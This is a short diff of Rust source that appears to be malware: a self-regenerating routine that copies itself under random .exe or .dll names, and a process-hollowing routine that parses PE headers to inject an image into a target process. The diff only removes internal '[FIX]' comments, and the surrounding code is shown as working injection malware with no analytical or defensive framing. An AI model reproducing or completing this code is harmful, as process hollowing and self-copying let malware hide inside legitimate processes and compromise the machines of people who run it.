@@ -818,7 +818,7 @@ fn regenerate() -> Option<PathBuf> {
         rand_str(8)
     );
     let dst = if cfg!(windows) {
-        dir.join(format!("{stem}{}", if is_dll() { ".dll" } else { ".exe" })) // [FIX 3]
+        dir.join(format!("{stem}{}", if is_dll() { ".dll" } else { ".exe" }))
     } else {
         dir.join(stem)
     };
@@ -1244,7 +1244,6 @@ fn rd_u64(p: &[u8], off: usize) -> Option<u64> {
     })
 }
 
-// [FIX 4] file-buffer export lookup so a hollowed dll starts at Run, not DllMain
 #[cfg(windows)]
 fn rva2off(img: &[u8], nsec: usize, sect: usize, rva: usize) -> Option<usize> {
     for i in 0..nsec {
@@ -1394,7 +1393,7 @@ fn hollow(target: &str) -> Result<String, String> {
     let nsec = rd_u16(&img, pe + 6).ok_or("bad nsec")? as usize;
     let optsz = rd_u16(&img, pe + 0x14).ok_or("bad optsz")? as usize;
     let opt = pe + 0x18;
-    let is_dll = rd_u16(&img, opt + 0x16).ok_or("bad characteristics")? & 0x2000 != 0; // [FIX 4]
+    let is_dll = rd_u16(&img, opt + 0x16).ok_or("bad characteristics")? & 0x2000 != 0;
     let size_img = rd_u32(&img, opt + 0x38).ok_or("bad image size")? as usize;
     let size_hdr = rd_u32(&img, opt + 0x3C).ok_or("bad header size")? as usize;
     let sect = opt + optsz;
